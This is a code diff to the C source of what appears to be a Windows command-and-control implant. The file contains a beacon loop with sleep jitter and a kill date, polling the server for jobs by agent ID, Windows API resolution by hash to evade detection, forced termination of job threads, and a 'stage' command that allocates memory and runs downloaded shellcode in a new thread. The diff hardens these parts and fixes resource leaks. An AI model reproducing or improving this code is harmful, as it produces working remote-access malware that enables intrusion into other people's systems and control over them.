@@ -27,6 +27,7 @@ typedef struct _JOB_ENTRY {
     DWORD  ID;
     HANDLE Thread;
     LONG   Active;
+    PVOID  Param;
 } JOB_ENTRY;
 
 static JOB_ENTRY g_Jobs[MAX_JOBS];
@@ -1055,14 +1056,27 @@ static DWORD WINAPI JobThread(LPVOID lpParam){
     TASK_PARSER parser = { 0 };
     TaskParserNew(&parser, p->Data, p->Length, p->Endian);
     p->Function(&parser);
+    int slot = p->Slot;
+    InterlockedExchangePointer(&g_Jobs[slot].Param, NULL);
     if (p->Data){
         memset(p->Data, 0, p->Length);
         LocalFree(p->Data);
     }
-    int slot = p->Slot;
     LocalFree(p);
     InterlockedExchange(&g_Jobs[slot].Active, 0);
     return 0;
+}
+
+static VOID ReapJobs(VOID){
+    for (int i = 0; i < MAX_JOBS; i++){
+        if (InterlockedCompareExchange(&g_Jobs[i].Active, 0, 0) != 0)
+            continue;
+        HANDLE h = g_Jobs[i].Thread;
+        if (h){
+            g_Jobs[i].Thread = NULL;
+            CloseHandle(h);
+        }
+    }
 }
 
 static BOOL StartJob(FnCommandHandler Function, PTASK_PARSER Parser){
@@ -1121,6 +1135,7 @@ static BOOL StartJob(FnCommandHandler Function, PTASK_PARSER Parser){
     g_Jobs[slot].ID = g_NextJob++;
     if (g_NextJob == 0)
         g_NextJob = 1;
+    g_Jobs[slot].Param = param;
     InterlockedExchange(&g_Jobs[slot].Active, 1);
 
     HANDLE h = pCreate(NULL, 0, JobThread, param, 0, NULL);
@@ -1178,10 +1193,17 @@ VOID CommandDispatcher(VOID){
             return;
         }
 
+        ReapJobs();
+
         DWORD delay = g_SleepTime * 1000;
         if (g_Jitter && pTick)
             delay += (DWORD)((ULONGLONG)delay * (pTick() % (g_Jitter + 1)) / 100);
         pSleep(delay);
+
+        if (!BeaconAllowed() || KillDatePassed()){
+            g_Connected = FALSE;
+            return;
+        }
 
         Package = PackageCreate(COMMAND_GET_JOB);
         PackageAddInt32(Package, g_AgentID);
@@ -1282,8 +1304,10 @@ VOID CommandJobKill(PTASK_PARSER Parser){
     BOOL killed = FALSE;
 
     HMODULE k32 = ResolveModuleH(H_KERNEL32);
-    if (!k32)
+    if (!k32){
+        SendText("jobkill: resolve failed");
         return;
+    }
 
     fn_TerminateThread pTerm = (fn_TerminateThread)ResolveFuncH(k32, H_TerminateThread);
     fn_Close pClose = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
@@ -1293,12 +1317,19 @@ VOID CommandJobKill(PTASK_PARSER Parser){
             continue;
         if (g_Jobs[i].ID != id)
             continue;
-        if (pTerm && g_Jobs[i].Thread)
-            pTerm(g_Jobs[i].Thread, 0);
+        if (!pTerm || !g_Jobs[i].Thread)
+            continue;
+        pTerm(g_Jobs[i].Thread, 0);
         InterlockedExchange(&g_Jobs[i].Active, 0);
-        if (pClose && g_Jobs[i].Thread)
+        if (pClose)
             pClose(g_Jobs[i].Thread);
         g_Jobs[i].Thread = NULL;
+        JOB_PARAM *param = (JOB_PARAM*)InterlockedExchangePointer(&g_Jobs[i].Param, NULL);
+        if (param){
+            if (param->Data)
+                LocalFree(param->Data);
+            LocalFree(param);
+        }
         killed = TRUE;
         break;
     }
@@ -1312,6 +1343,7 @@ VOID CommandJobKill(PTASK_PARSER Parser){
 
 VOID CommandStage(PTASK_PARSER Parser){
     typedef LPVOID (WINAPI* fn_Alloc)(LPVOID, SIZE_T, DWORD, DWORD);
+    typedef BOOL (WINAPI* fn_FreeMem)(LPVOID, SIZE_T, DWORD);
     typedef HANDLE (WINAPI* fn_CreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
     typedef BOOL (WINAPI* fn_Close)(HANDLE);
 
@@ -1324,7 +1356,7 @@ VOID CommandStage(PTASK_PARSER Parser){
 
     WCHAR wpath[256];
     int n = 0;
-    while (n < 255 && (UINT32)n < pathLen && path[n]){
+    while (n < 200 && (UINT32)n < pathLen && path[n]){
         wpath[n] = (WCHAR)(UCHAR)path[n];
         n++;
     }
@@ -1350,6 +1382,7 @@ VOID CommandStage(PTASK_PARSER Parser){
     }
 
     fn_Alloc pAlloc = (fn_Alloc)ResolveFuncH(k32, H_VirtualAlloc);
+    fn_FreeMem pFreeMem = (fn_FreeMem)ResolveFuncH(k32, H_VirtualFree);
     fn_CreateThread pCreate = (fn_CreateThread)ResolveFuncH(k32, H_CreateThread);
     fn_Close pClose = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
     if (!pAlloc || !pCreate){
@@ -1370,6 +1403,7 @@ VOID CommandStage(PTASK_PARSER Parser){
 
     HANDLE h = pCreate(NULL, 0, (LPTHREAD_START_ROUTINE)mem, NULL, 0, NULL);
     if (!h){
+        if (pFreeMem) pFreeMem(mem, 0, MEM_RELEASE);
         SendText("stage: thread failed");
         return;
     }
